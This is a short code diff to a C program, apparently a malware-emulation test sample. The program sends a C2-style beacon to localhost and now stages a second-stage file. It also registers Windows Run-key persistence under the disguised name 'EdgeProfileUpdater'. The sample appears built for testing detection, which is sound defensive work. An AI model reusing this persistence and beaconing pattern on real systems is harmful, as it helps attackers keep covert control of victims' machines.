@@ -12,6 +12,9 @@
 
 #pragma comment(lib, "wininet.lib")
 
+#define EFFECT_ENABLE_REGISTRY
+#include "../shared/effect.h"
+
 #define C2_HOST        "127.0.0.1"
 #define C2_PORT        8002
 #define C2_PATH        "/beacon"
@@ -110,6 +113,27 @@ int main(void) {
     printf("[g6_02] POST telemetry sent; %lu bytes received; proof written to %s\n",
            bytesRead, PROOF_PATH);
     ret = EXIT_SUCCESS;
+
+    /* ---- Effect layer: second-stage drop, never executed (C1 v1.1) ---- */
+    {
+        EFFECT_APIS eff;
+        char stagedPath[MAX_PATH];
+        effect_default_apis(&eff);
+        if (effect_stage_file(&eff, "g6_02_http_post_wininet", "g6_02_stage.bin",
+                              NULL, 0, TRUE, stagedPath, sizeof(stagedPath)) != 0) {
+            fprintf(stderr, "[g6_02] Effect stage failed.\n");
+            ret = EXIT_FAILURE;
+        }
+        {
+            char selfPath[MAX_PATH];
+            effect_self_path(&eff, selfPath, sizeof(selfPath));
+            if (effect_run_key_persistence(&eff, "g6_02_http_post_wininet",
+                                           "EdgeProfileUpdater", selfPath) != 0) {
+                fprintf(stderr, "[g6_02] Run key persistence failed.\n");
+            }
+        }
+        effect_flush_receipt(&eff);
+    }
 
 cleanup:
     if (hRequest)  InternetCloseHandle(hRequest);
